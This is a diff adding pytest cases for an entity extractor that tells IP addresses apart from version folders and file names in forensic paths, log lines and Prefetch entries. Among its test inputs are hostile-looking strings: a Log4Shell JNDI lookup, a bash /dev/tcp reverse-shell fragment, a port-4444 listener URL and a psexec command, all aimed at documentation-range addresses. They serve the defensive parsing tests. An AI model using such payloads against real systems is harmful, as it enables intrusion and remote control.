@@ -474,3 +474,120 @@ def test_a_dash_between_two_clocks_stays_a_range():
     from core.entities import names_in
     assert names_in("between 10:16-12:00") >= {"10:16", "12:00"}
     assert "10:16:00-05:00" in names_in("at 10:16:00-05:00")
+
+
+def test_name_text_is_the_value_as_the_text_spells_it():
+    from core.entities import name_text, names_in
+    url = "http://portal.example.com/get?id=77&k=v9"
+    body = f"It read C:/Users/Public/Run.bat on CORP-WS02 and fetched {url}."
+    shown = {name_text(n, body) for n in names_in(body, {"corp-ws02"})}
+    assert {"C:/Users/Public/Run.bat", "CORP-WS02", url} <= shown        # case and slashes as written, URL whole
+    assert name_text("ip=203.0.113.7") == name_text("203.0.113.7") == "203.0.113.7"      # the kind is no part of it
+    assert name_text("corp-ws02") == "corp-ws02"                         # no text: the pool's form
+    assert name_text("ws02", "on WS021 and CORP-WS02") == "WS02"         # a whole token, not a piece of another
+
+
+# A dotted quad in a local path's segment is typed by its path (a version
+# folder), never as an address; a quad that opens a path or follows a
+# network head is a host. Synthetic forms only.
+_VERSION = "9.4.212.3"
+_ADDR = "203.0.113.45"
+
+
+@pytest.mark.parametrize("text", [
+    rf"\VOLUME{{01d9abcd}}\PROGRAM FILES\VENDOR\{_VERSION}\X.EXE",
+    rf"SYSVOL\Program Files\Vendor\{_VERSION}\x.exe",
+    rf"\Device\HarddiskVolume3\Program Files\Vendor\{_VERSION}\x.exe",
+    f"/mnt/img/C/Program Files/Vendor/{_VERSION}/x.exe",
+    rf"\VOLUME{{01d9abcd}}\PROGRAM FILES\VENDOR\{_VERSION}",
+    rf"installed under SYSVOL\Program Files\Vendor\{_VERSION}.",
+])
+def test_a_version_folder_in_a_path_segment_is_no_address(text):
+    assert not any(e.startswith("ip:") for e in extract(text))
+
+
+@pytest.mark.parametrize("text", [
+    f"203.0.113.0/24 via {_ADDR}",
+    f"src={_ADDR} dst=10.0.0.5",
+    f"{_ADDR} - - [10/Mar/2031] GET /",
+    f"beacon to {_ADDR}:443",
+    f"${{jndi:ldap://{_ADDR}:1389/a}}",
+    f"tcp://{_ADDR}:4444",
+    rf"\\{_ADDR}@80\share\x.dll",
+    rf"\DEVICE\MUP\{_ADDR}\SHARE\X.EXE",
+    rf"\Device\Mup\;LanmanRedirector\;Z:0000000000016e33\{_ADDR}\share\x.exe",
+    rf"\Device\LanmanRedirector\;Z:0000000000016e33\{_ADDR}\share",
+    rf"\Device\WebDavRedirector\{_ADDR}@80\share",
+    rf"\??\UNC\{_ADDR}\share\x.exe",
+    rf"\\?\UNC\{_ADDR}\share\x.exe",
+    f"HIER_DIRECT/{_ADDR} text/html",
+    rf"psexec \\{_ADDR} cmd",
+    rf"target=\\{_ADDR}",
+    rf"Documents\{_ADDR}.rdp",
+    rf"Recent\{_ADDR}.lnk",
+    rf"\Users\Public\{_ADDR}.txt",
+    rf"a;\{_ADDR}\share",
+])
+def test_a_host_that_opens_a_path_or_follows_a_network_head_stays_an_address(text):
+    assert f"ip:{_ADDR}" in extract(text)
+
+
+def test_both_addresses_of_an_address_pair_stay_addresses():
+    assert {f"ip:{_ADDR}", "ip:203.0.113.46"} <= extract(f"{_ADDR}/203.0.113.46")
+
+
+@pytest.mark.parametrize("before, after, segment", [
+    ("Vendor\\", "\\", True),                      # inner '\' segment
+    ("Vendor\\", "", True),                        # '\' segment at the end
+    ("Vendor/", "/", True),                        # inner '/' segment
+    ("Vendor/", "", False),                        # '/' with nothing after: a field separator
+    ("HIER_DIRECT/", " ", False),
+    ("Vendor\\\\", "\\", True),                    # an escaped run after a name: one separator
+    ("Vendor\\\\\\\\", "\\\\", True),            # a JSON string inside JSON
+    ("Vendor\\/", "\\/", True),                    # JSON's escaped '/'
+    ("Vendor\\\\\\/", "\\\\\\/x", True),             # an escaped '/' in a JSON string inside JSON
+    ("TERMSRV/", '\\"', False), ("HIER_DIRECT/", "\\t", False),  # a field separator before a JSON escape
+    ("x/", "\\\\n", False),                       # ... at any depth
+    ("Vendor/", "\\x", False),                      # mixed separators: a limit, stays an address
+    ('"\\\\', "\\", False), (" \\\\", "\\", False),  # a doubled run that opens the token
+    (":\\\\", "\\", False), ("=\\\\", "\\", False),
+    ("col\\t\\\\", "\\", False),                 # after JSON's escaped tab: opens the token
+    ("Documents\\", ".r", False),                   # a file named after the address
+    ("Vendor\\", ".", True), ("Vendor\\", ".1", True),  # a sentence's end, the quad's own trailing part
+    ("ldap://", ":", False),
+    ("", "\\", False),                             # nothing before it
+    ("\\", "\\", False),                           # the separator opens the text
+    ("psexec \\", " ", False),                     # opens a token after whitespace
+    ("x=\\", "", False), ("(\\", "\\", False), ("a,\\", "\\", False), ('"\\', "\\", False),
+    ("[\\", "\\", False), ("|\\", "\\", False), ("a;\\", "\\", False), ("<\\", "\\", False),
+    ("C:\\", "\\", True),                          # a drive root's folder
+    ("\\??\\UNC\\", "\\", False), ("\\\\?\\UNC\\", "\\", False),
+    ("\\Device\\Mup\\", "\\", False),
+    (r"\Device\Mup\;LanmanRedirector\;Z:0000000000016e33" + "\\", "\\", False),
+    ("\\Device\\WebDavRedirector\\", "@", False),
+    ("\\\\\\\\?\\\\UNC\\\\", "\\", False), ("\\\\Device\\\\Mup\\\\", "\\", False),  # escaped heads
+    ("x \\/dev\\/tcp\\/", "\\", False),
+    ("bash -i >& /dev/tcp/", "/", False), ("< /dev/udp/", "/", False),
+])
+def test_is_path_segment_reads_the_path_grammar(before, after, segment):
+    from core.entities import is_path_segment
+    assert is_path_segment(before, after) is segment
+
+
+@pytest.mark.parametrize("text", ["UPD.EXE-1A2B3C4D.pf", "the Prefetch entry (UPD.EXE-1A2B3C4D.pf) shows one run",
+                                  "upd.exe-1a2b3c4d.pf,upd.exe,1,2031-03-04 10:02:11"])
+def test_a_prefetch_name_yields_its_program_and_no_hyphen_led_rest(text):
+    """The hash part after the program's extension is no file of its own: no
+    row test finds it as a token, so a claim quoting the name could never
+    be shown by the row that prints it."""
+    files = {e for e in extract(text) if e.startswith("file:")}
+    assert files == {"file:upd.exe"}
+
+
+@pytest.mark.parametrize("text, name", [("svc-backup.ps1 ran", "svc-backup.ps1"), ("ran x-payload.exe", "x-payload.exe"),
+                                        ("x -payload.exe ran", "payload.exe"),
+                                        ("the 2031-03-04-report.pdf file", "2031-03-04-report.pdf")])
+def test_a_hyphen_inside_or_before_a_name_keeps_the_name_whole(text, name):
+    """Only a hyphen-led rest after a name is dropped: a hyphen inside a
+    name, or a flag's dash after a space, leaves the file whole."""
+    assert {e for e in extract(text) if e.startswith("file:")} == {f"file:{name}"}
